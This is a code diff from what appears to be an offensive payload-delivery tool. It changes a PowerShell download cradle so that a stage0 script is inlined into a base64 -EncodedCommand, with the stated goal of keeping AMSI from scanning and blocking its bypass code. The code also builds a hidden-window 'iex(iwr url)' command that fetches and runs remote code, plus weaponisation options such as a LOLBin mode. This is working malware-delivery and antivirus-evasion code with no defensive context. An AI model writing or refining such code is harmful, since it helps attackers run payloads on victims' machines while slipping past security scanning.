@@ -473,10 +473,15 @@ def _apply_cradle_evasion():
         _remove_run_cmd()
         _remove_stage1_hta()
         if needs_stage0:
-            download_url = url.replace('stage1.ps1', 'stage0.ps1')
+            # Inline stage0 content directly into the encoded command.
+            # A two-stage download (encoded cmd → stage0 → stage1) fails
+            # because AMSI scans stage0 and blocks the bypass code before
+            # it can execute.  Inlining runs everything in one script block
+            # under -EncodedCommand, and Terminal has no character limit.
+            cmd = _generate_stage0(url).rstrip('\n')
+            _remove_stage0()
         else:
-            download_url = url
-        cmd = f'iex(iwr {download_url})'
+            cmd = f'iex(iwr {url})'
         enc = base64.b64encode(cmd.encode('utf-16-le')).decode()
         new_line = f'let PAYLOAD_COMMAND = `powershell -w 1 -e {enc}`;'
     elif _weapon_flags['lolbin']:
